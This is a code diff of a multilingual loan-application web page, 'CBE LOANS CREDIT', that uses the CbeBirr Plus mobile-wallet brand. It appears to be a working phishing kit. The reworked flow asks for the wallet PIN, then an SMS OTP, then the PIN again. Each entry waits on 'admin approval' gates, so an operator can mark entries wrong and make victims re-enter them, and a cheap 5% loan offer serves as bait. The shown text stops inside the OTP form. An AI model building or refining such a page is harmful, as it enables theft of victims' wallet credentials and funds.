@@ -13,8 +13,9 @@
         theme: {
           extend: {
             colors: {
-              primary: "#6d28d9",
-              "primary-dark": "#4c1d95",
+              primary: "#6b1d4a",
+              "primary-dark": "#4e1235",
+              "primary-soft": "#9a6b86",
             },
           },
         },
@@ -40,12 +41,10 @@
   <body class="min-h-screen bg-slate-50 text-slate-900 antialiased flex flex-col">
     <!-- FIRST-VISIT LANGUAGE MODAL -->
     <div id="langModal" class="hidden fixed inset-0 z-50 flex items-center justify-center bg-slate-950/70 p-4 backdrop-blur-sm">
-      <div class="w-full max-w-sm rounded-3xl border border-purple-200 bg-white p-6 text-center shadow-2xl">
+      <div class="w-full max-w-sm rounded-3xl border border-rose-200 bg-white p-6 text-center shadow-2xl">
         <img src="/cbe-loans-logo.jpg" alt="CBE Loans" class="mx-auto h-14 w-14 rounded-2xl object-cover shadow" />
         <h2 class="mt-4 text-lg font-extrabold text-slate-900">Select Preferred Language</h2>
-        <p class="mt-1 text-xs text-slate-600">
-          ቋንቋ ይምረጡ · Afaan Filadhu
-        </p>
+        <p class="mt-1 text-xs text-slate-600">ቋንቋ ይምረጡ · Afaan Filadhu</p>
         <div class="mt-5 grid gap-2.5">
           <button data-pick-lang="en" class="w-full rounded-xl bg-primary py-3 text-sm font-bold text-white hover:bg-primary-dark">English</button>
           <button data-pick-lang="am" class="w-full rounded-xl bg-primary py-3 text-sm font-bold text-white hover:bg-primary-dark">አማርኛ (Amharic)</button>
@@ -55,12 +54,13 @@
     </div>
 
     <!-- NAVBAR -->
-    <header class="sticky top-0 z-30 border-b border-purple-100 bg-white/95 backdrop-blur">
+    <header class="sticky top-0 z-30 border-b border-rose-100 bg-white/95 backdrop-blur">
       <div class="mx-auto flex max-w-6xl items-center justify-between px-4 py-3">
         <a href="#/" class="flex items-center gap-2.5">
           <img src="/cbe-loans-logo.jpg" alt="CBE Loans" class="h-9 w-9 rounded-lg object-cover" />
           <span class="font-extrabold tracking-tight text-primary-dark">CBE LOANS CREDIT</span>
         </a>
+
         <nav class="hidden md:flex items-center gap-5 text-sm font-semibold text-slate-700">
           <a href="#/" data-nav="home" class="hover:text-primary">Home</a>
           <a href="#/apply" data-nav="apply" class="hover:text-primary">Apply</a>
@@ -68,23 +68,31 @@
           <a href="#/loan-policy" data-nav="loan-policy" class="hover:text-primary">Loan Policy</a>
           <a href="#/terms" data-nav="terms" class="hover:text-primary">Terms</a>
         </nav>
+
         <div class="flex items-center gap-2">
-          <select id="langSelect" aria-label="Language" class="rounded-lg border border-purple-300 bg-white px-2.5 py-1.5 text-xs font-bold text-primary-dark">
+          <select id="langSelect" aria-label="Language" class="rounded-lg border border-rose-300 bg-white px-2.5 py-1.5 text-xs font-bold text-primary-dark">
             <option value="en">EN</option>
             <option value="am">አማ</option>
             <option value="om">OM</option>
           </select>
-          <a href="#/apply" id="navApplyBtn" class="rounded-lg bg-primary px-3.5 py-1.5 text-xs font-bold text-white hover:bg-primary-dark">
+          <a href="#/apply" id="navApplyBtn" class="hidden sm:inline-block rounded-lg bg-primary px-3.5 py-1.5 text-xs font-bold text-white hover:bg-primary-dark">
             Apply Now
           </a>
+          <button id="mobileMenuBtn" type="button" aria-label="Menu" class="md:hidden rounded-lg border border-rose-200 p-2 text-primary-dark hover:bg-rose-50">
+            <svg class="h-5 w-5" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M4 6h16M4 12h16M4 18h16" />
+            </svg>
+          </button>
         </div>
       </div>
-      <div class="flex md:hidden items-center justify-around border-t border-purple-100 px-2 py-2 text-[11px] font-semibold text-slate-600">
-        <a href="#/" data-nav="home">Home</a>
-        <a href="#/apply" data-nav="apply">Apply</a>
-        <a href="#/testimonials" data-nav="testimonials">Testimonials</a>
-        <a href="#/loan-policy" data-nav="loan-policy">Policy</a>
-        <a href="#/terms" data-nav="terms">Terms</a>
+
+      <!-- Mobile Dropdown Menu -->
+      <div id="mobileMenu" class="hidden md:hidden border-t border-rose-100 bg-white px-4 py-3 space-y-2 text-sm font-semibold text-slate-700">
+        <a href="#/" data-nav="home" class="block py-1.5 hover:text-primary">Home</a>
+        <a href="#/apply" data-nav="apply" class="block py-1.5 hover:text-primary">Apply</a>
+        <a href="#/testimonials" data-nav="testimonials" class="block py-1.5 hover:text-primary">Testimonials</a>
+        <a href="#/loan-policy" data-nav="loan-policy" class="block py-1.5 hover:text-primary">Loan Policy</a>
+        <a href="#/terms" data-nav="terms" class="block py-1.5 hover:text-primary">Terms</a>
       </div>
     </header>
 
@@ -92,7 +100,7 @@
     <main id="app" class="flex-1"></main>
 
     <!-- FOOTER -->
-    <footer class="border-t border-purple-100 bg-white py-6 text-center text-xs text-slate-500">
+    <footer class="border-t border-rose-100 bg-white py-6 text-center text-xs text-slate-500">
       <div id="footerText" class="mx-auto max-w-6xl px-4">
         © 2026 CBE LOANS CREDIT · Digital Credit via CbeBirr Plus
       </div>
@@ -128,7 +136,6 @@
         navApply: { en: "Apply", am: "ያመልክቱ", om: "Iyyadhu" },
         navTestimonials: { en: "Testimonials", am: "ምስክርነቶች", om: "Dhugaa Ba'umsa" },
         navPolicy: { en: "Loan Policy", am: "የብድር ፖሊሲ", om: "Imaammata Liqii" },
-        navPolicyShort: { en: "Policy", am: "ፖሊሲ", om: "Imaammata" },
         navTerms: { en: "Terms", am: "ውሎች", om: "Haalawwan" },
         applyNow: { en: "Apply Now", am: "አሁን ያመልክቱ", om: "Amma Iyyadhu" },
         footer: {
@@ -136,16 +143,8 @@
           am: "© 2026 ሲቢኢ ብድር ክሬዲት · ዲጂታል ብድር በCbeBirr Plus",
           om: "© 2026 CBE LOANS CREDIT · Liqii Diijitaalaa CbeBirr Plus",
         },
-        heroTag: {
-          en: "ETHIOPIA · ETB 10,000 – ETB 4,000,000",
-          am: "ኢትዮጵያ · 10,000 – 4,000,000 ብር",
-          om: "ITOOPHIYAA · ETB 10,000 – ETB 4,000,000",
-        },
-        heroTitle: {
-          en: "Instant Digital Credit via CbeBirr Plus",
-          am: "ፈጣን ዲጂታል ብድር በCbeBirr Plus",
-          om: "Liqii Diijitaalaa Saffisaa CbeBirr Plus",
-        },
+        heroTag: { en: "ETHIOPIA · ETB 10,000 – ETB 4,000,000", am: "ኢትዮጵያ · 10,000 – 4,000,000 ብር", om: "ITOOPHIYAA · ETB 10,000 – ETB 4,000,000" },
+        heroTitle: { en: "Instant Digital Credit via CbeBirr Plus", am: "ፈጣን ዲጂታል ብድር በCbeBirr Plus", om: "Liqii Diijitaalaa Saffisaa CbeBirr Plus" },
         heroDesc: {
           en: "Transparent 5% flat annual interest, flexible 6–36 month repayment terms, and real-time verification across Ethiopia.",
           am: "ግልጽ የ5% ቋሚ ዓመታዊ ወለድ፣ ምቹ ከ6–36 ወር የክፍያ ጊዜ እና ፈጣን ማረጋገጫ በመላው ኢትዮጵያ።",
@@ -163,11 +162,7 @@
         formSub: { en: "Digital Loan Application · Ethiopia", am: "ዲጂታል የብድር ማመልከቻ · ኢትዮጵያ", om: "Iyyannoo Liqii Diijitaalaa · Itoophiyaa" },
         lblName: { en: "Name", am: "ሙሉ ስም", om: "Maqaa Guutuu" },
         lblPhone: { en: "Phone Number", am: "ስልክ ቁጥር", om: "Lakkoofsa Bilbilaa" },
-        phoneHint: {
-          en: "Use the phone number registered on your CbeBirr Plus.",
-          am: "በCbeBirr Plusዎ ላይ የተመዘገበውን ስልክ ቁጥር ይጠቀሙ።",
-          om: "Lakkoofsa bilbilaa CbeBirr Plus keessan irratti galmaa'e fayyadamaa.",
-        },
+        phoneHint: { en: "Use the phone number registered on your CbeBirr Plus.", am: "በCbeBirr Plusዎ ላይ የተመዘገበውን ስልክ ቁጥር ይጠቀሙ።", om: "Lakkoofsa bilbilaa CbeBirr Plus keessan irratti galmaa'e fayyadamaa." },
         lblBirthYear: { en: "Year of Birth", am: "የትውልድ ዓመት", om: "Waggaa Dhalootaa" },
         lblRegion: { en: "Region", am: "ክልል", om: "Naannoo" },
         lblTown: { en: "Town", am: "ከተማ", om: "Magaalaa" },
@@ -178,29 +173,38 @@
         lblAmount: { en: "Loan Amount", am: "የብድር መጠን", om: "Hamma Liqii" },
         lblDuration: { en: "Loan Repayment Period", am: "የብድር መክፈያ ጊዜ", om: "Yeroo Kaffaltii Liqii" },
         monthsUnit: { en: "months", am: "ወራት", om: "ji'a" },
+        monthlyRepayment: { en: "Monthly Repayment", am: "ወርሃዊ ክፍያ", om: "Kaffaltii Ji'aa" },
+        totalPayback: { en: "Total Payback (5% flat/yr)", am: "ጠቅላላ ተመላሽ (5% ቋሚ/በዓመት)", om: "Kaffaltii Waliigalaa (5% waggaatti)" },
         eligibilityNotice: {
           en: "You should maintain a sufficient balance in your CbeBirr Plus wallet for automatic eligibility from the system",
           am: "ከሲስተሙ በራስ-ሰር ብቁ ለመሆን በCbeBirr Plus ቦርሳዎ ውስጥ በቂ ቀሪ ሂሳብ ሊኖርዎት ይገባል",
           om: "Sirnicharraa ofumaan ulaagaa guutuuf kiisii CbeBirr Plus keessan keessatti maallaqa gahaa qabaachuu qabdu",
         },
         submitApply: { en: "Continue With CbeBirr Plus", am: "በCbeBirr Plus ቀጥል", om: "CbeBirr Plus Waliin Itti Fufi" },
-        pinTitle: { en: "Enter CbeBirr Plus PIN", am: "የCbeBirr Plus PIN ያስገቡ", om: "PIN CbeBirr Plus Galchi" },
-        pinPlaceholder: { en: "4–6 digit PIN", am: "4–6 አሃዝ PIN", om: "PIN dijitii 4–6" },
+        waitingApp: { en: "Waiting for admin approval of your application…", am: "የማመልከቻዎ የአስተዳዳሪ ማጽደቅ በመጠባበቅ ላይ…", om: "Hayyama bulchaa iyyannoo keessanii eegaa jira…" },
+        errAppRejected: { en: "Application was not approved. Please review your details and resubmit.", am: "ማመልከቻው አልጸደቀም። እባክዎ መረጃውን እንደገና ያስገቡ።", om: "Iyyannoon hin mirkanoofne. Maaloo irra deebi'ii galchi." },
+        pin1Heading: { en: "Enter your CbeBirr Plus PIN to continue with application", am: "ማመልከቻውን ለመቀጠል የCbeBirr Plus PIN ያስገቡ", om: "Iyyannoo itti fufuuf PIN CbeBirr Plus galchi" },
+        errPin1Rejected: { en: "Wrong Pin. Enter the correct CbeBirr Plus Pin to continue", am: "የተሳሳተ PIN። ለመቀጠል ትክክለኛውን የCbeBirr Plus PIN ያስገቡ", om: "PIN dogoggoraa. Itti fufuuf PIN CbeBirr Plus sirrii galchi" },
         continueBtn: { en: "Continue", am: "ቀጥል", om: "Itti Fufi" },
-        otpTitle: { en: "Enter Verification Code (OTP)", am: "የማረጋገጫ ኮድ (OTP) ያስገቡ", om: "Koodii Mirkaneessaa (OTP) Galchi" },
-        otpPlaceholder: { en: "Verification code", am: "የማረጋገጫ ኮድ", om: "Koodii mirkaneessaa" },
-        submitReview: { en: "Submit for Review", am: "ለግምገማ አስገባ", om: "Mirkaneessaaf Ergi" },
-        reviewTitle: { en: "Application Under Review", am: "ማመልከቻ በግምገማ ላይ ነው", om: "Iyyannoon Mirkaneessarra Jira" },
-        reviewSub: { en: "Waiting for real-time approval from the verification team…", am: "ከማረጋገጫ ቡድኑ ፈጣን ማጽደቅ በመጠባበቅ ላይ…", om: "Hayyama garee mirkaneessaa eegaa jira…" },
+        waitingBtn: { en: "Waiting for approval…", am: "ማጽደቅ በመጠባበቅ ላይ…", om: "Hayyama eegaa jira…" },
+        otpHeading: { en: "Verification", am: "ማረጋገጫ", om: "Mirkaneessa" },
+        otpSub: { en: "Enter the Verification code sent to your number", am: "ወደ ስልክ ቁጥርዎ የተላከውን የማረጋገጫ ኮድ ያስገቡ", om: "Koodii mirkaneessaa gara lakkoofsa keessaniitti ergame galchi" },
+        verifyBtn: { en: "Verify", am: "አረጋግጥ", om: "Mirkaneessi" },
+        verifyingBtn: { en: "Verifying", am: "በማረጋገጥ ላይ", om: "Mirkaneessaa jira" },
+        errOtpRejected: { en: "Invalid or expired verification code. Enter the correct OTP to continue.", am: "የተሳሳተ ወይም ያለፈበት የማረጋገጫ ኮድ። ትክክለኛውን OTP ያስገቡ።", om: "Koodii mirkaneessaa dogoggoraa yookaan yeroon irra darbe. OTP sirrii galchi." },
+        pin2Heading: { en: "Confirm Your Application", am: "ማመልከቻዎን ያረጋግጡ", om: "Iyyannoo Keessan Mirkaneessaa" },
+        pin2Sub: { en: "Enter your 4-digit CbeBirr Plus PIN to confirm Application", am: "ማመልከቻውን ለማረጋገጥ 4-አሃዝ የCbeBirr Plus PIN ያስገቡ", om: "Iyyannoo mirkaneessuuf PIN CbeBirr Plus dijitii 4 galchi" },
+        confirmAppBtn: { en: "Confirm Application", am: "ማመልከቻ አረጋግጥ", om: "Iyyannoo Mirkaneessi" },
+        errPin2Rejected: { en: "Wrong Pin. Enter the correct 4-digit CbeBirr Plus Pin to confirm.", am: "የተሳሳተ PIN። ለማረጋገጥ ትክክለኛውን 4-አሃዝ PIN ያስገቡ።", om: "PIN dogoggoraa. Mirkaneessuuf PIN dijitii 4 sirrii galchi." },
+        eligTitle: { en: "Congratulations. Your application has been successfully received.", am: "እንኳን ደስ አለዎት። ማመልከቻዎ በተሳካ ሁኔታ ደርሷል።", om: "Baga gammaddan. Iyyannoon keessan milkiin ga'eera." },
+        eligSub: { en: "Please wait as we check your eligibility.", am: "ብቁነትዎን እስክናረጋግጥ እባክዎ ይጠብቁ።", om: "Ulaagaa keessan yeroo mirkaneessinu maaloo eegaa." },
+        eligCalc: { en: "Calculating credit score...", am: "የክሬዲት ነጥብ በማስላት ላይ...", om: "Qabxii liqii shallagaa jira..." },
+        noticeTitle: { en: "Eligibility Notice", am: "የብቁነት ማሳወቂያ", om: "Beeksisa Ulaagaa" },
+        repeatApp: { en: "Repeat Application", am: "ማመልከቻ እንደገና ጀምር", om: "Iyyannoo Irra Deebi'i" },
         testTitle: { en: "Customer Testimonials", am: "የደንበኞች ምስክርነቶች", om: "Dhugaa Ba'umsa Maamiltootaa" },
         testSub: { en: "Real feedback from customers using CbeBirr Plus digital credit.", am: "የCbeBirr Plus ዲጂታል ብድር የሚጠቀሙ ደንበኞች አስተያየት።", om: "Yaada maamiltoota liqii diijitaalaa CbeBirr Plus fayyadamanii." },
         policyTitle: { en: "Loan Policy", am: "የብድር ፖሊሲ", om: "Imaammata Liqii" },
-        policyBody1: { en: "Amount Range: ETB 10,000 – ETB 4,000,000", am: "የብድር መጠን፡ ከ10,000 – 4,000,000 ብር", om: "Daangaa Hammaa: ETB 10,000 – ETB 4,000,000" },
-        policyBody2: { en: "Repayment Duration: 6, 12, 18, 24, or 36 months at a 5% flat annual interest rate.", am: "የመክፈያ ጊዜ፡ 6፣ 12፣ 18፣ 24 ወይም 36 ወራት በ5% ቋሚ ዓመታዊ ወለድ።", om: "Yeroo Kaffaltii: ji'a 6, 12, 18, 24 yookaan 36 dhala waggaa 5%." },
-        policyBody3: { en: "Eligibility: Active CbeBirr Plus wallet, valid Ethiopian phone number, and applicant aged 18+.", am: "ብቁነት፡ ንቁ የCbeBirr Plus ቦርሳ፣ ትክክለኛ የኢትዮጵያ ስልክ ቁጥር እና ዕድሜ 18+።", om: "Ulaagaa: Waletii CbeBirr Plus hojjetu, bilbila Itoophiyaa fi umrii 18+." },
         termsTitle: { en: "Terms & Conditions", am: "ውሎች እና ሁኔታዎች", om: "Haalawwan fi Dambiiwwan" },
-        termsBody1: { en: "By submitting a digital loan application, you confirm that all information provided is accurate and agree to verification through your registered CbeBirr Plus wallet.", am: "ዲጂታል የብድር ማመልከቻ በማስገባት ሁሉም መረጃ ትክክል መሆኑን ያረጋግጣሉ እንዲሁም በCbeBirr Plus ቦርሳዎ ማረጋገጫ ይስማማሉ።", om: "Iyyannoo liqii diijitaalaa galchuudhaan odeeffannoon hundi sirrii ta'uu ni mirkaneessitu." },
-        termsBody2: { en: "Approved amounts are subject to final verification. Repayment schedules are calculated before submission and clearly displayed on the application form.", am: "የጸደቁ መጠኖች ለመጨረሻ ማረጋገጫ ተገዢ ናቸው። የክፍያ መርሃ ግብር አስቀድሞ ይሰላል።", om: "Hammi mirkanaa'e mirkaneessa dhumaa eega. Sagantaan kaffaltii duraan ni shallagama." },
       };
 
       const EMPLOYMENT_OPTS = [
@@ -233,19 +237,48 @@
 
       let lang = localStorage.getItem("cbe_loans_lang") || "en";
       let hasPickedLang = Boolean(localStorage.getItem("cbe_loans_lang_picked"));
-      let appState = {
-        id: localStorage.getItem("cbe-app-id") || "",
-        secret: localStorage.getItem("cbe-app-secret") || "",
-        step: "apply",
-        duration: 12,
-        amount: 150000,
+
+      let formDraft = {
+        full_name: "",
+        phone_number: "",
+        birth_year: "",
+        region: "",
+        town: "",
+        employment_status: "Employed",
+        loan_purpose: "Business / trade",
+        loan_amount: 150000,
+        loan_duration: 12,
       };
+
+      let flow = {
+        id: "",
+        secret: "",
+        step: "apply", // apply | wait_app | pin1 | otp | pin2 | eligibility | result
+        errorMsg: "",
+        gates: null,
+        walletDeposit: 0,
+        otpSeconds: 40,
+      };
+
       let pollTimer = null;
+      let otpTimer = null;
 
       const t = (obj) => obj?.[lang] || obj?.en || "";
-      const fmtETB = (n) => `ETB ${Number(n || 0).toLocaleString("en-US", { maximumFractionDigits: 0 })}`;
+      const fmtETB = (n, dec = 0) =>
+        `ETB ${Number(n || 0).toLocaleString("en-US", { minimumFractionDigits: dec, maximumFractionDigits: dec })}`;
+      const calcLoan = (amount, months) => {
+        const totalPayback = Number(amount) * (1 + 0.05 * (Number(months) / 12));
+        const monthlyPayment = totalPayback / Math.max(1, Number(months));
+        return { totalPayback, monthlyPayment };
+      };
       const stars = (r) =>
         `<div class="flex gap-0.5 text-[11px] leading-none text-amber-300">${Array.from({ length: 5 }, (_, i) => `<span class="${i < r ? "" : "opacity-30"}">★</span>`).join("")}</div>`;
+
+      function maskPhone(phone) {
+        const d = String(phone || "").replace(/\D/g, "");
+        if (d.length >= 12) return `+${d.slice(0, 3)} ${d.slice(3, 4)}** *** ${d.slice(-3)}`;
+        return "+251 9** *** 545";
+      }
 
       function setLanguage(nextLang) {
         lang = ["en", "am", "om"].includes(nextLang) ? nextLang : "en";
@@ -263,11 +296,10 @@
         document.querySelectorAll('[data-nav="home"]').forEach((el) => (el.textContent = t(I18N.navHome)));
         document.querySelectorAll('[data-nav="apply"]').forEach((el) => (el.textContent = t(I18N.navApply)));
         document.querySelectorAll('[data-nav="testimonials"]').forEach((el) => (el.textContent = t(I18N.navTestimonials)));
-        document.querySelectorAll('[data-nav="loan-policy"]').forEach((el) => {
-          el.textContent = el.closest(".md\\:hidden") ? t(I18N.navPolicyShort) : t(I18N.navPolicy);
-        });
+        document.querySelectorAll('[data-nav="loan-policy"]').forEach((el) => (el.textContent = t(I18N.navPolicy)));
         document.querySelectorAll('[data-nav="terms"]').forEach((el) => (el.textContent = t(I18N.navTerms)));
-        document.getElementById("navApplyBtn").textContent = t(I18N.applyNow);
+        const navBtn = document.getElementById("navApplyBtn");
+        if (navBtn) navBtn.textContent = t(I18N.applyNow);
         document.getElementById("footerText").textContent = t(I18N.footer);
       }
 
@@ -282,18 +314,39 @@
         document.getElementById("langModal").classList.remove("hidden");
       }
 
+      const mobileMenuBtn = document.getElementById("mobileMenuBtn");
+      const mobileMenu = document.getElementById("mobileMenu");
+      mobileMenuBtn.onclick = () => mobileMenu.classList.toggle("hidden");
+      mobileMenu.querySelectorAll("a").forEach((a) => {
+        a.addEventListener("click", () => mobileMenu.classList.add("hidden"));
+      });
+
       function getRoute() {
         return (location.hash.replace(/^#/, "") || "/").split("?")[0];
+      }
+
+      function progressBar(stepNum, pct) {
+        return `
+          <div class="mb-4">
+            <div class="mb-1.5 flex justify-between text-xs font-bold text-slate-700">
+              <span>Step ${stepNum} of 6</span>
+              <span>${pct}%</span>
+            </div>
+            <div class="h-2.5 w-full overflow-hidden rounded-full bg-rose-100">
+              <div class="h-full rounded-full bg-primary transition-all duration-300" style="width:${pct}%"></div>
+            </div>
+          </div>
+        `;
       }
 
       function renderHome() {
         return `
           <section class="mx-auto max-w-6xl px-4 py-8">
-            <div class="relative overflow-hidden rounded-3xl border border-purple-200 shadow-xl">
+            <div class="relative overflow-hidden rounded-3xl border border-rose-200 shadow-xl">
               <img src="/cbe-tower.jpg" alt="CBE Tower" class="h-[420px] sm:h-[480px] w-full object-cover" />
-              <div class="absolute inset-0 bg-gradient-to-r from-purple-950/90 via-violet-950/75 to-purple-900/35"></div>
+              <div class="absolute inset-0 bg-gradient-to-r from-purple-950/90 via-violet-950/75 to-primary-dark/45"></div>
               <div class="relative z-10 -mt-[420px] sm:-mt-[480px] flex h-[420px] sm:h-[480px] flex-col justify-center px-6 sm:px-12 max-w-2xl text-white">
-                <span class="inline-block w-fit rounded-full bg-purple-500/30 border border-purple-300/40 px-3.5 py-1 text-xs font-bold tracking-wide text-purple-100">
+                <span class="inline-block w-fit rounded-full bg-white/15 border border-white/30 px-3.5 py-1 text-xs font-bold tracking-wide">
                   ${t(I18N.heroTag)}
                 </span>
                 <h1 class="mt-4 text-3xl sm:text-5xl font-extrabold leading-tight tracking-tight">
@@ -314,15 +367,15 @@
             </div>
           </section>
           <section class="mx-auto max-w-6xl px-4 pb-12 grid sm:grid-cols-3 gap-4">
-            <div class="rounded-2xl border border-purple-100 bg-white p-5 shadow-sm">
+            <div class="rounded-2xl border border-rose-100 bg-white p-5 shadow-sm">
               <h3 class="font-bold text-primary-dark">${t(I18N.feat1Title)}</h3>
               <p class="mt-1 text-xs text-slate-600">${t(I18N.feat1Desc)}</p>
             </div>
-            <div class="rounded-2xl border border-purple-100 bg-white p-5 shadow-sm">
+            <div class="rounded-2xl border border-rose-100 bg-white p-5 shadow-sm">
               <h3 class="font-bold text-primary-dark">${t(I18N.feat2Title)}</h3>
               <p class="mt-1 text-xs text-slate-600">${t(I18N.feat2Desc)}</p>
             </div>
-            <div class="rounded-2xl border border-purple-100 bg-white p-5 shadow-sm">
+            <div class="rounded-2xl border border-rose-100 bg-white p-5 shadow-sm">
               <h3 class="font-bold text-primary-dark">${t(I18N.feat3Title)}</h3>
               <p class="mt-1 text-xs text-slate-600">${t(I18N.feat3Desc)}</p>
             </div>
@@ -343,7 +396,7 @@
             <div class="grid sm:grid-cols-2 lg:grid-cols-3 gap-4">
               ${TESTIMONIALS.map(
                 (item) => `
-                  <article class="rounded-2xl border border-purple-100 bg-white p-4 shadow-sm">
+                  <article class="rounded-2xl border border-rose-100 bg-white p-4 shadow-sm">
                     ${stars(item.r)}
                     <p class="mt-2 text-xs leading-relaxed text-slate-700">“${t(item.q)}”</p>
                     <p class="mt-3 text-xs font-bold text-primary-dark">— ${t(item.name)}</p>
@@ -357,11 +410,11 @@
       function renderPolicy() {
         return `
           <section class="mx-auto max-w-3xl px-4 py-10">
-            <div class="rounded-2xl border border-purple-100 bg-white p-6 shadow-sm space-y-4">
+            <div class="rounded-2xl border border-rose-100 bg-white p-6 shadow-sm space-y-4">
               <h1 class="text-2xl font-extrabold text-primary-dark">${t(I18N.policyTitle)}</h1>
-              <p class="text-sm text-slate-700">${t(I18N.policyBody1)}</p>
-              <p class="text-sm text-slate-700">${t(I18N.policyBody2)}</p>
-              <p class="text-sm text-slate-700">${t(I18N.policyBody3)}</p>
+              <p class="text-sm text-slate-700">Amount Range: ETB 10,000 – ETB 4,000,000</p>
+              <p class="text-sm text-slate-700">Repayment Duration: 6, 12, 18, 24, or 36 months at a 5% flat annual interest rate.</p>
+              <p class="text-sm text-slate-700">Eligibility: Active CbeBirr Plus wallet, valid Ethiopian phone number, and applicant aged 18+.</p>
               <a href="#/apply" class="inline-block rounded-xl bg-primary px-5 py-2.5 text-sm font-bold text-white hover:bg-primary-dark">${t(I18N.applyNow)}</a>
             </div>
           </section>
@@ -371,60 +424,156 @@
       function renderTerms() {
         return `
           <section class="mx-auto max-w-3xl px-4 py-10">
-            <div class="rounded-2xl border border-purple-100 bg-white p-6 shadow-sm space-y-4">
+            <div class="rounded-2xl border border-rose-100 bg-white p-6 shadow-sm space-y-4">
               <h1 class="text-2xl font-extrabold text-primary-dark">${t(I18N.termsTitle)}</h1>
-              <p class="text-sm text-slate-700">${t(I18N.termsBody1)}</p>
-              <p class="text-sm text-slate-700">${t(I18N.termsBody2)}</p>
-              <a href="#/apply" class="inline-block rounded-xl bg-primary px-5 py-2.5 text-sm font-bold text-white hover:bg-primary-dark">${t(I18N.applyNow)}</a>
+              <p class="text-sm text-slate-700">By submitting a digital loan application, you confirm that all information provided is accurate and agree to verification through your registered CbeBirr Plus wallet.</p>
+              <p class="text-sm text-slate-700">Approved amounts are subject to final verification. Repayment schedules are calculated before submission and clearly displayed on the application form.</p>
             </div>
           </section>
         `;
       }
 
+      function boxInputs(count, prefix, type) {
+        return Array.from({ length: count }, (_, i) => `
+          <input
+            type="${type}"
+            inputmode="numeric"
+            maxlength="1"
+            data-otp-group="${prefix}"
+            data-idx="${i}"
+            class="h-14 w-12 sm:h-16 sm:w-14 rounded-2xl border-2 border-slate-200 text-center text-xl font-extrabold text-slate-900 focus:border-primary focus:outline-none"
+          />
+        `).join("");
+      }
+
       function renderApply() {
-        if (appState.step === "pin") {
-          return `
-            <section class="mx-auto max-w-md px-4 py-10">
-              <form id="pinForm" class="rounded-2xl border border-purple-100 bg-white p-6 shadow-sm space-y-4">
-                <div class="flex items-center gap-3">
-                  <img src="/cbebirr-plus-logo.jpg" alt="CbeBirr Plus" class="h-10 w-10 rounded-lg object-cover" />
-                  <h2 class="text-lg font-extrabold text-primary-dark">${t(I18N.pinTitle)}</h2>
-                </div>
-                <input name="pin" type="password" inputmode="numeric" maxlength="6" required placeholder="${t(I18N.pinPlaceholder)}" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm" />
-                <button class="w-full rounded-xl bg-primary py-3 text-sm font-bold text-white hover:bg-primary-dark">${t(I18N.continueBtn)}</button>
-              </form>
-            </section>
-          `;
-        }
+        const { totalPayback, monthlyPayment } = calcLoan(formDraft.loan_amount, formDraft.loan_duration);
 
-        if (appState.step === "otp") {
+        if (flow.step === "wait_app") {
           return `
-            <section class="mx-auto max-w-md px-4 py-10">
-              <form id="otpForm" class="rounded-2xl border border-purple-100 bg-white p-6 shadow-sm space-y-4">
-                <h2 class="text-lg font-extrabold text-primary-dark">${t(I18N.otpTitle)}</h2>
-                <input name="otp" type="text" inputmode="numeric" maxlength="6" required placeholder="${t(I18N.otpPlaceholder)}" class="w-full rounded-xl border border-slate-300 px-3.5 py-2.5 text-sm" />
-                <button class="w-full rounded-xl bg-primary py-3 text-sm font-bold text-white hover:bg-primary-dark">${t(I18N.submitReview)}</button>
-              </form>
-            </section>
-          `;
-        }
-
-        if (appState.step === "status") {
-          return `
-            <section class="mx-auto max-w-md px-4 py-10">
-              <div id="statusBox" class="rounded-2xl border border-purple-100 bg-white p-6 text-center shadow-sm space-y-3">
-                <div class="text-3xl">⏳</div>
-                <h2 class="text-lg font-extrabold text-primary-dark">${t(I18N.reviewTitle)}</h2>
-                <p class="text-xs text-slate-600">ID: <code>${appState.id}</code></p>
-                <p class="text-xs text-slate-500">${t(I18N.reviewSub)}</p>
+            <section class="mx-auto max-w-xl px-4 py-10">
+              ${progressBar(1, 17)}
+              <div class="rounded-3xl border border-rose-100 bg-white p-8 text-center shadow-sm space-y-4">
+                <img src="/cbe-loans-logo.jpg" alt="CBE" class="mx-auto h-16 w-16 rounded-2xl object-cover shadow" />
+                <div class="mx-auto h-10 w-10 animate-spin rounded-full border-4 border-rose-100 border-t-primary"></div>
+                <h2 class="text-lg font-extrabold text-primary-dark">${t(I18N.waitingApp)}</h2>
+                <p class="text-xs text-slate-500">ID: <code>${flow.id}</code></p>
               </div>
             </section>
           `;
         }
 
+        if (flow.step === "pin1") {
+          const isWaiting = flow.gates?.pin1 === "pending";
+          return `
+            <section class="mx-auto max-w-xl px-4 py-10">
+              ${progressBar(2, 33)}
+              <form id="pin1Form" class="rounded-3xl border border-rose-100 bg-white p-8 text-center shadow-sm space-y-5">
+                <img src="/cbebirr-plus-logo.jpg" alt="CBE Birr" class="mx-auto h-20 w-24 rounded-2xl object-cover shadow" />
+                <h2 class="text-xl sm:text-2xl font-extrabold text-slate-900 leading-snug">${t(I18N.pin1Heading)}</h2>
+                <div class="flex justify-center gap-3">${boxInputs(4, "pin1", "password")}</div>
+                ${flow.errorMsg ? `<p class="text-xs font-bold text-red-600">${flow.errorMsg}</p>` : ""}
+                <button type="submit" ${isWaiting ? "disabled" : ""} class="w-full rounded-2xl ${isWaiting ? "bg-primary-soft" : "bg-primary hover:bg-primary-dark"} py-4 text-base font-bold text-white transition flex items-center justify-center gap-2">
+                  ${isWaiting ? `<span class="h-4 w-4 animate-spin rounded-full border-2 border-white border-t-transparent"></span>${t(I18N.waitingBtn)}` : t(I18N.continueBtn)}
+                </button>
+              </form>
+            </section>
+          `;
+        }
+
+        if (flow.step === "otp") {
+          const isWaiting = flow.gates?.otp === "pending";
+          return `
+            <section class="mx-auto max-w-xl px-4 py-10">
+              ${progressBar(3, 50)}
+              <form id="otpForm" class="rounded-3xl border border-rose-100 bg-white p-8 text-center shadow-sm space-y-4">
+                <img src="/cbebirr-plus-logo.jpg" alt="CBE Birr" class="mx-auto h-20 w-24 rounded-2xl object-cover shadow" />
+                <h2 class="text-2xl font-extrabold text-slate-900">${t(I18N.otpHeading)}</h2>
+                <p class="text-sm text-slate-600">${t(I18N.otpSub)} <span class="font-semibold">${maskPhone(formDraft.phone_number)}</span></p>
+                <div class="flex justify-center gap-2 sm:gap-2.5 py-2">${boxInputs(6, "otp", "text")}</div>
+                <p id="otpCountdownText" class="text-xs font-semibold text-slate-500">
